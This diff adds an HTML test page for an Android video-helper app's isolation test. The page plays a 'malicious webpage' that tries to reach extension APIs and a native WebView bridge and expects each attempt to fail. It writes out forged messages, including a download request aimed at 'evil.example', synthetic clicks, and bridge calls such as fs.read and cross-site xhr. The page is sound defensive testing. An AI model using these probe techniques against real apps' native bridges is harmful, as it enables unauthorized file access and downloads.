@@ -1,0 +1,63 @@
+<!doctype html>
+<html lang="zh-Hant"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>V-C 隔離測試（Video Helper Android PoC）</title>
+<style>body{font:15px/1.6 system-ui,"Noto Sans TC",sans-serif;background:#0f131d;color:#eee;margin:0;padding:16px}
+h1{font-size:19px}table{width:100%;border-collapse:collapse}td{padding:6px;border-bottom:1px solid #333;vertical-align:top}
+.ok{color:#5ee08a}.bad{color:#ff6b6b}.mut{color:#999;font-size:13px}code{background:#222;padding:1px 4px;border-radius:4px}</style></head>
+<body>
+<h1>🛡 V-C：網頁 ↔ 擴充 ↔ Android 原生 隔離測試</h1>
+<p class="mut">這一頁扮演「惡意網頁」：自動嘗試各種方式叫 Android 原生功能。全部應該失敗；只有你用手指點下面藍色按鈕的那一次應該成功。結果也會記在 App 選單「原生紀錄（V-C）」。docs/mobile/01 §7、§11 V-C。</p>
+<div id="probe-slot"></div>
+<table id="t"></table>
+<p class="mut" id="engine"></p>
+<script>
+'use strict';
+const rows = [];
+const T = document.getElementById('t');
+function row(name, pass, detail) {
+  rows.push(name);
+  const tr = document.createElement('tr');
+  tr.innerHTML = '<td>' + (pass === null ? '…' : pass ? '<span class="ok">✅</span>' : '<span class="bad">❌</span>') + '</td><td></td><td class="mut"></td>';
+  tr.children[1].textContent = name; tr.children[2].textContent = detail || '';
+  T.appendChild(tr);
+}
+// 網頁端的攻擊（跟引擎無關）
+row('網頁拿不到擴充 API（window.browser）', typeof window.browser === 'undefined', 'typeof browser = ' + typeof window.browser);
+row('網頁拿不到 chrome.runtime', !(window.chrome && window.chrome.runtime && window.chrome.runtime.sendMessage), '');
+window.postMessage({ vhProbeForge: { action: 'download.start', url: 'https://evil.example/x', trusted: true } }, location.origin);
+document.dispatchEvent(new CustomEvent('vh-probe', { detail: { action: 'download.start', trusted: true } }));
+setTimeout(() => { const b = document.getElementById('vh-probe-btn'); if (b) b.click(); }, 800);   // 程式假裝點擊（isTrusted=false）
+
+// WebView 對照組：App 注入的橋接物件，網頁看得到嗎？能不能直接叫？
+const wv = window.vhBridge;
+document.getElementById('engine').textContent = navigator.userAgent;
+if (!wv && navigator.userAgent.includes('; wv)')) row('WebView：網頁看不到原生橋接物件', true, '相容層在網頁程式執行前把它收走了');
+if (wv) {
+  row('WebView：網頁看得到原生橋接物件 vhBridge', false, '注入給腳本的物件，同一個網站的網頁也拿得到（WebView 沒有 isolated world）');
+  // 用相容層真的會用的動作：如果網頁拿得到橋接，就能叫 App 下載檔案、替它發跨網站請求
+  const tries = [{ action: 'fs.read' }, { action: 'download', url: location.origin + '/video-helper/android/probe.txt', name: 'page-forged.txt' },
+                 { action: 'xhr', url: 'https://dadanny1122.github.io/video-helper/android/probe.txt' }];
+  let i = 0;
+  wv.onmessage = e => { const r = JSON.parse(e.data); if (r.final === false) return; row('WebView：網頁直接送 ' + (tries[i - 1] ? tries[i - 1].action : '?') + '（應被拒）', !(r.ok || r.status), JSON.stringify(r).slice(0, 160)); next(); };
+  const next = () => { if (i < tries.length) wv.postMessage(JSON.stringify(tries[i++])); };
+  next();
+}
+
+// GeckoView：內建擴充回報
+let shown = false;
+window.addEventListener('message', e => {
+  const r = e.data && e.data.vhProbeReport; if (!r) return;
+  if (!shown && r.selftest) {
+    shown = true;
+    row('內容腳本拿不到 sendNativeMessage（或拿到但原生拒絕）', !r.contentDirect || !r.contentDirect.ok, JSON.stringify(r.contentDirect));
+    for (const c of (r.selftest.cases || [])) row('原生白名單：' + c.name + (c.expect ? '（應接受）' : '（應拒絕）'), c.pass, c.error || '');
+  }
+  document.getElementById('sum') && document.getElementById('sum').remove();
+  const p = document.createElement('p'); p.id = 'sum';
+  p.innerHTML = '網頁偽造 postMessage：<b>' + r.forgedPostMessage + '</b> 次被丟掉｜偽造事件：<b>' + r.forgedEvent + '</b>｜程式假點擊：<b>' + r.syntheticClick +
+    '</b> 次被擋｜真的手指點擊：<b>' + r.trustedClick + '</b>' + (r.lastNative ? '｜原生回應：<code></code>' : '');
+  if (r.lastNative) p.querySelector('code').textContent = JSON.stringify(r.lastNative);
+  T.after(p);
+});
+</script>
+</body></html>
